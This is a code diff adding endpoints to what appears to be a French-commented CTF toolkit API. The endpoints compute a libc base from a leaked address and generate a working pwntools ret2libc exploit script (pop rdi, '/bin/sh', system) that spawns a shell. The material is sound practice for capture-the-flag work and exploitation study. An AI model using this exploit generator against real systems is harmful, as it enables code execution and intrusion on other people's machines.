@@ -11,7 +11,7 @@ from pydantic import BaseModel
 
 from .. import binary_tools
 from .. import challenges_core as core
-from ..process_utils import run_cmd, tool_available
+from ..process_utils import run_cmd, run_cmd_full, tool_available
 
 router = APIRouter(prefix="/api/rev", tags=["rev"])
 
@@ -231,6 +231,170 @@ io.interactive()
     out_path = loot / f"ropchain_ret2win_{body.win_symbol}.py"
     out_path.write_text(snippet)
     return {"win_address": hex(addr), "snippet": snippet, "saved_to": f"loot/{out_path.name}"}
+
+
+def _find_dynsym_address(path, symbol: str) -> int | None:
+    """Adresse d'un symbole dans la table de symboles DYNAMIQUE (`nm -D`) --
+    contrairement à la table normale, elle n'est jamais strippée sur une
+    libc partagée, donc ça marche même sur la libc système."""
+    if not tool_available("nm"):
+        return None
+    r = run_cmd_full(["nm", "-D", str(path)], timeout=20)
+    if not r.ok:
+        return None
+    for line in r.stdout.splitlines():
+        parts = line.split()
+        if len(parts) < 3 or not parts[0]:
+            continue
+        # nm -D affiche souvent "system@@GLIBC_2.2.5" -> on compare le nom
+        # sans le suffixe de version.
+        name = parts[-1].split("@@")[0].split("@")[0]
+        if name == symbol:
+            try:
+                return int(parts[0], 16)
+            except ValueError:
+                continue
+    return None
+
+
+def _find_string_offset(path, target: str) -> int | None:
+    """Offset de la première occurrence EXACTE d'une chaîne (ex: "/bin/sh")
+    via `strings -a -t x` (adresse en hexa de chaque chaîne trouvée)."""
+    r = run_cmd_full(["strings", "-a", "-t", "x", str(path)], timeout=30)
+    if not r.ok:
+        return None
+    for line in r.stdout.splitlines():
+        parts = line.split(None, 1)
+        if len(parts) == 2 and parts[1] == target:
+            try:
+                return int(parts[0], 16)
+            except ValueError:
+                continue
+    return None
+
+
+class LibcBaseFromLeakBody(BaseModel):
+    leaked_addr: str
+    symbol: str  # ex: "puts", "system", "printf" -- la fonction dont l'adresse a fuité
+    libc_relpath: str
+
+
+@router.post("/{ctf}/{cat}/{chall}/libc-base-from-leak")
+def libc_base_from_leak(ctf: str, cat: str, chall: str, body: LibcBaseFromLeakBody):
+    """Calcule la base réelle de la libc à partir d'une adresse fuitée (ex: via
+    puts(puts@got) qui affiche l'adresse réelle de puts en mémoire) : base =
+    fuite - offset_du_symbole_dans_le_fichier_libc. À réutiliser comme
+    libc_base dans /ropchain-ret2libc. C'est l'étape qui manque quand la libc
+    est PIE (le cas quasi systématique aujourd'hui) -- sans elle, libc_base=0
+    pointe dans le vide et la chaîne segfault."""
+    libc = _resolve(ctf, cat, chall, body.libc_relpath)
+    if not libc.exists():
+        raise HTTPException(404, "libc introuvable dans files/")
+    offset = _find_dynsym_address(libc, body.symbol)
+    if offset is None:
+        raise HTTPException(404, f"symbole '{body.symbol}' introuvable dans cette libc")
+    leaked = int(body.leaked_addr, 16) if body.leaked_addr.lower().startswith("0x") else int(body.leaked_addr)
+    base = leaked - offset
+    if base <= 0 or base % 0x1000 != 0:
+        return {
+            "base": hex(base), "warning":
+            "la base ne tombe pas sur une page (multiple de 0x1000) -- vérifie "
+            "que l'adresse fuitée correspond bien à ce symbole précis",
+        }
+    return {"base": hex(base)}
+
+
+class Ret2libcBody(BaseModel):
+    offset: int
+    libc_relpath: str
+    libc_base: str = "0"  # "0" seulement si la libc fournie N'EST PAS PIE (rare) --
+    # sinon calcule-la d'abord avec /libc-base-from-leak à partir d'une fuite
+    binary_has_pop_rdi: bool = True  # sinon, cherche le gadget dans la libc
+
+
+@router.post("/{ctf}/{cat}/{chall}/ropchain-ret2libc")
+def ropchain_ret2libc(ctf: str, cat: str, chall: str, relpath: str, body: Ret2libcBody):
+    """Chaîne ret2libc classique : pop rdi ; ret -> "/bin/sh" -> ret (align.
+    pile) -> system(). Cherche automatiquement system() et "/bin/sh" dans la
+    libc fournie (fichier du challenge), et le gadget pop rdi dans le
+    binaire (ou la libc si absent du binaire). Fonctionne tel quel sans
+    ASLR ; avec ASLR, passe `libc_base` (adresse fuitée au préalable)."""
+    src = _resolve(ctf, cat, chall, relpath)
+    libc = _resolve(ctf, cat, chall, body.libc_relpath)
+    if not libc.exists():
+        raise HTTPException(404, "libc introuvable dans files/")
+    if not tool_available("ROPgadget"):
+        raise HTTPException(409, "ROPgadget non installé")
+
+    system_off = _find_dynsym_address(libc, "system")
+    binsh_off = _find_string_offset(libc, "/bin/sh")
+    if system_off is None or binsh_off is None:
+        raise HTTPException(404, "system() ou \"/bin/sh\" introuvable dans cette libc")
+
+    gadget_source = src if body.binary_has_pop_rdi else libc
+    r = run_cmd_full(["ROPgadget", "--binary", str(gadget_source)], timeout=90)
+    pop_rdi = ret_only = None
+    for line in r.stdout.splitlines():
+        if " : " not in line:
+            continue
+        addr, instr = line.split(" : ", 1)
+        instr = instr.strip()
+        if pop_rdi is None and instr == "pop rdi ; ret":
+            pop_rdi = int(addr.strip(), 16)
+        if ret_only is None and instr == "ret":
+            ret_only = int(addr.strip(), 16)
+    if pop_rdi is None:
+        raise HTTPException(
+            404,
+            "gadget 'pop rdi ; ret' introuvable dans "
+            f"{'le binaire' if body.binary_has_pop_rdi else 'la libc'} — "
+            "réessaie avec binary_has_pop_rdi inversé, ou cherche-le toi-même",
+        )
+
+    base = int(body.libc_base, 16) if body.libc_base.lower().startswith("0x") else int(body.libc_base)
+    pop_rdi_abs = pop_rdi if body.binary_has_pop_rdi else pop_rdi + base
+    system_abs = system_off + base
+    binsh_abs = binsh_off + base
+    ret_abs = (ret_only + base) if (ret_only and not body.binary_has_pop_rdi) else ret_only
+
+    pie_note = (
+        "# libc_base=0 -> fonctionne seulement si l'ASLR est désactivée ou si tu as\n"
+        "# déjà la base réelle. Sinon : fuite d'abord une adresse libc (ex: via puts\n"
+        "# sur son propre GOT), calcule base = fuite - offset_connu, relance avec\n"
+        "# libc_base=<base>.\n" if base == 0 else ""
+    )
+    ret_line = f"RET_ALIGN = {hex(ret_abs)}  # gadget 'ret' seul, pour l'alignement pile (glibc récente, movaps)\n" if ret_abs else ""
+    ret_in_chain = "p64(RET_ALIGN) + " if ret_abs else ""
+    snippet = f'''#!/usr/bin/env python3
+# Chaine ret2libc generee par CTF Toolkit
+from pwn import *
+
+exe = ELF('./files/{src.name}')
+libc = ELF('./files/{libc.name}')
+context.binary = exe
+
+OFFSET = {body.offset}
+POP_RDI = {hex(pop_rdi_abs)}
+BINSH   = {hex(binsh_abs)}
+SYSTEM  = {hex(system_abs)}
+{ret_line}{pie_note}
+payload = b"A" * OFFSET
+payload += p64(POP_RDI) + p64(BINSH)
+payload += {ret_in_chain}p64(SYSTEM)
+
+io = exe.process()
+io.sendline(payload)
+io.interactive()
+'''
+    loot = core.challenge_dir(ctf, cat, chall) / "loot"
+    loot.mkdir(exist_ok=True)
+    out_path = loot / "ropchain_ret2libc.py"
+    out_path.write_text(snippet)
+    return {
+        "pop_rdi": hex(pop_rdi_abs), "system": hex(system_abs), "binsh": hex(binsh_abs),
+        "ret_align": hex(ret_abs) if ret_abs else None,
+        "snippet": snippet, "saved_to": f"loot/{out_path.name}",
+    }
 
 
 class CyclicFindBody(BaseModel):
